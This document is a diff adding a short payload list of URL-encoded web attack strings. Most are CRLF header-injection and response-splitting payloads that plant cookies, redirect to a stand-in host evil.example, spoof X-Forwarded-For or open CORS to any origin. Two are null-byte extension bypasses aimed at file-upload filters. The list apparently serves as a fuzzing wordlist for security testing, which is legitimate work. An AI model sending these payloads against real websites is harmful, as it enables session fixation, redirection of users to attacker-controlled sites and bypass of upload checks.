@@ -1,0 +1,11 @@
+%0d%0aSet-Cookie:%20session=attacker
+%0d%0aLocation:%20http://evil.example
+foo%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK
+%0aSet-Cookie:x=1
+x%00.php
+file.php%00.jpg
+%0d%0aX-Forwarded-For:127.0.0.1
+/%0d%0aSet-Cookie:crlf=injection
+%0D%0ARefresh:0;url=http://evil.example
+%0d%0aAccess-Control-Allow-Origin:%20*
+%250d%250aSet-Cookie:%2520a=b
